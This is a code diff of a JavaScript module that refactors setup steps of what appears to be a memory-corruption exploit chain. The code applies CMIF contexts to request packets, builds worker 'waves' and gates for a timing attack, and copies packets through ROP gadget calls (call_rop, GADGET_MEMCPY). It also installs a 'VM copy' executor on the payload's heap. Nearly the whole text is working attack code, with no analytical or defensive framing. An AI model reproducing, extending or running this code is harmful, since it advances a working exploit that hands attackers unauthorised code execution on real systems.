     clearPkt,
     pinPkt,
     prePkt
 }) {
-    // S9: CMIF contexts.
-    for (var i = 0; i < 13; i++) {
-        var ctx = (i === 0 || (i >= 2 && i <= 5)) ? 3 : 9;
+    for (let roleIndex = 0; roleIndex < REQ.length; roleIndex++) {
+        if (!REQ[roleIndex]) {
+            continue;
+        }
 
-        if (i !== 9) {
-            applyCmifContext(REQ[i], ctx);
+        let contextId = 9;
+
+        if (roleIndex === 0 || roleIndex === 2) {
+            contextId = 3;
+        }
+
+        if (roleIndex !== 9) {
+            applyCmifContext(REQ[roleIndex], contextId);
         }
     }
+
     applyCmifContext(pinPkt, 9);
     applyCmifContext(clearPkt, 9);
     applyCmifContext(prePkt, 9);
@@ -568,6 +691,11 @@ export function applyCmifContexts({
     return {ok: true};
 }
 
+/**
+ * S10: build the plans, gates and packet backups the wave orchestrator sends. A
+ * sent worker mutates its own frame, so pin, clear and pre each keep a pristine
+ * copy to restore from before the next wave.
+ */
 export async function prepareWaveInfrastructure({
     helpers,
     REQ,
@@ -580,41 +708,89 @@ export async function prepareWaveInfrastructure({
     triggerBuf,
     triggerHandle,
     config,
-    rootSession
+    rootSession,
+    scheduling
 }) {
-    let clearSendIndex;
-    let gates;
-    let pinSendIndex;
-    let preSendIndex;
-    let roleHandles;
-    let sendIndices;
-    let waveData;
-    let waveExtra;
-    let workerResources;
-    // S10: Wave infrastructure.
-    roleHandles = [
-        saveClones[0], storageHandle, rootClones[0], rootClones[1],
-        rootClones[2], rootClones[3], saveClones[1], saveClones[2],
-        saveClones[3], 0, saveClones[4], saveClones[5], triggerHandle
-    ];
+    const prepStartedAt = Date.now();
+    const roleHandles = [];
+    roleHandles[0] = saveClones[0];
+    roleHandles[1] = storageHandle;
+    roleHandles[2] = rootClones[0];
+    roleHandles[6] = saveClones[1];
+    roleHandles[7] = saveClones[2];
+    roleHandles[8] = saveClones[3];
+    roleHandles[9] = 0;
+    roleHandles[10] = saveClones[4];
+    roleHandles[11] = saveClones[5];
+    roleHandles[12] = triggerHandle;
 
-    gates = createGateBlock();
-    var plans = helpers.buildPlans({config: config, REQ, clearPkt,
+    const gates = createGateBlock();
+
+    const plans = helpers.buildPlans({config: config, REQ, clearPkt,
         gates, pinPkt, prePkt, roleHandles,
         rootSession: rootSession, triggerBuf});
-    sendIndices = plans.map(findLastSendIndex);
-    pinSendIndex = findSendForPacket(plans[9], pinPkt);
-    clearSendIndex = findSendForPacket(plans[9], clearPkt);
-    preSendIndex = findSendForPacket(plans[9], prePkt);
+    /* Array.from, not map: map skips the empty slots of the sparse plans array and leaves
+     * undefined holes instead of the -1 the wave analysis expects for an inactive role. */
+    const sendIndices = Array.from(plans, plan => plan ? findLastSendIndex(plan) : -1);
+    const pinSendIndex = findSendForPacket(plans[9], pinPkt);
+    const clearSendIndex = findSendForPacket(plans[9], clearPkt);
+    const preSendIndex = findSendForPacket(plans[9], prePkt);
 
-    waveData = buildWaveFrames(plans, REQ, triggerBuf, sendIndices);
-    workerResources = allocWorkerResources(13);
+    const waveData = buildWaveFrames(plans, REQ, triggerBuf, sendIndices);
 
-    var pinBk = allocPage(0x2000); call_rop(GADGET_MEMCPY, pinBk, pinPkt, 0x1000n);
-    var clearBk = allocPage(0x2000); call_rop(GADGET_MEMCPY, clearBk, clearPkt, 0x1000n);
-    var preBk = allocPage(0x2000); call_rop(GADGET_MEMCPY, preBk, prePkt, 0x1000n);
+    const workerResources = allocWorkerResources(config.workerRoles);
 
-    waveExtra = {
+    /*
+     * Install the VM copy wave now, before the pin and candidate phases: its frame, table and
+     * stack allocations belong to the payload's heap, but the resident-code scan and program
+     * build are too slow to run inside a copy window. The pool stays unlaunched until the copy
+     * phase, so the pin wave keeps its raw workers and its timing.
+     */
+    let vmCopyExecutor = null;
+
+    try {
+        vmCopyExecutor = createVmCopyWaveExecutor({
+            plans,
+            config,
+            gates,
+            scheduling,
+            waveData,
+            REQ
+        });
+    } catch (error) {
+        return failedStep("vm-copy-init-failed", String(error?.message || error));
+    }
+
+    if (isVerboseLogging()) {
+        await verboseLog("VM copy wave: " + vmCopyExecutor.layout.workerPlans.length +
+            " workers · roles=" + vmCopyExecutor.roles.join(",") +
+            " · slots=0x" + vmCopyExecutor.handleSlots.release.toString(16) +
+            "/0x" + vmCopyExecutor.handleSlots.trigger.toString(16) +
+            " · prep=" + (Date.now() - prepStartedAt) + " ms · layout=" +
+            vmCopyExecutor.buildMs.layout + " ms · workers=" +
+            vmCopyExecutor.buildMs.workers + " ms");
+
+        const install = vmCopyExecutor.buildMs.install;
+
+        await verboseLog("VM copy install: program=" + install.program +
+            " ms · state=" + install.state + " ms · code=" + install.code +
+            " ms · sizes=" + install.sizes + " ms · alloc=" + install.alloc +
+            " ms · compile=" + install.compile + " ms · frame=" + install.frame +
+            " ms · write=" + install.write + " ms");
+    }
+
+    /*
+     * Probe packet backups: role 9 restores each probe packet before sending it per copy, so
+     * the three packets keep their original bytes across waves.
+     */
+    const pinBk = allocPage(0x2000);
+    call_rop(GADGET_MEMCPY, pinBk, pinPkt, 0x1000n);
+    const clearBk = allocPage(0x2000);
+    call_rop(GADGET_MEMCPY, clearBk, clearPkt, 0x1000n);
+    const preBk = allocPage(0x2000);
+    call_rop(GADGET_MEMCPY, preBk, prePkt, 0x1000n);
+
+    const waveExtra = {
         packets: [
             { pkt: pinPkt, backup: pinBk },
             { pkt: clearPkt, backup: clearBk },
@@ -624,10 +800,17 @@ export async function prepareWaveInfrastructure({
         triggerFirstByte: 0x2F
     };
 
-    return {ok: true, clearSendIndex, gates, pinSendIndex, preSendIndex, roleHandles, sendIndices, waveData, waveExtra, workerResources};
+    return {ok: true, clearSendIndex, gates, pinSendIndex, preSendIndex,
+        roleHandles, sendIndices, vmCopyExecutor, waveData, waveExtra, workerResources};
 }
 
+/** Failure shape shared by the setup steps: a reason code plus optional detail. */
 function failedStep(failureReason, failureDetail) {
-    return {ok: false, failureReason,
-        ...(failureDetail ? {failureDetail} : {})};
+    const result = {ok: false, failureReason};
+
+    if (failureDetail) {
+        result.failureDetail = failureDetail;
+    }
+
+    return result;
 }
